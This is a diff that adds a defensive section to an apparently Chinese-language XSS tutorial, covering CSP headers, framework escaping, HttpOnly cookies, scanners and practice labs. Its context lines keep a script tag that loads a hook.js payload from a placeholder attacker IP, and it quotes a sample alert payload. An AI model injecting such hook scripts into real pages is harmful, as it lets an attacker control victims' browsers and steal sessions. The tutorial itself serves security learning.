@@ -406,3 +406,37 @@ Options:
 ```
 <script src="http://<IP>:3000/hook.js"></script>
 ```
+
+---
+
+## 0x06 现代 XSS 防护机制
+
+> 现代 Web 安全在 XSS 防护方面有了显著进步：
+
+### Content Security Policy (CSP)
+> CSP 是目前最有效的 XSS 防御手段之一，通过 HTTP 响应头限制页面可加载的资源来源：
+> ```
+> Content-Security-Policy: default-src 'self'; script-src 'self' https://cdn.example.com; style-src 'self' 'unsafe-inline'
+> ```
+> - `script-src 'self'` — 只允许加载同源脚本
+> - 禁止内联脚本（`<script>alert(1)</script>` 将被阻止）
+> - 使用 `nonce` 或 `hash` 白名单机制允许特定内联脚本
+
+### 现代框架的自动转义
+> - React、Vue、Angular 等前端框架默认对输出进行 HTML 转义
+> - 但仍需注意 `dangerouslySetInnerHTML`（React）、`v-html`（Vue）等不安全 API
+
+### HttpOnly Cookie
+> - 设置 `HttpOnly` 标志的 Cookie 无法通过 `document.cookie` 读取
+> - 有效防止通过 XSS 窃取会话 Cookie
+
+### 现代 XSS 检测工具
+> | 工具 | 说明 |
+> | --- | --- |
+> | [XSStrike](https://github.com/s0md3v/XSStrike) | 智能 XSS 检测，支持 WAF 绕过 |
+> | [Dalfox](https://github.com/hahwul/dalfox) | 快速 XSS 扫描工具（Go 编写） |
+> | [Burp Suite](https://portswigger.net/burp) | 专业版内置 XSS 扫描 |
+> | [OWASP ZAP](https://www.zaproxy.org/) | 免费的 XSS 自动检测 |
+
+### 推荐学习
+> - [PortSwigger XSS Labs](https://portswigger.net/web-security/cross-site-scripting) — 从入门到高级的 XSS 实验室（免费）
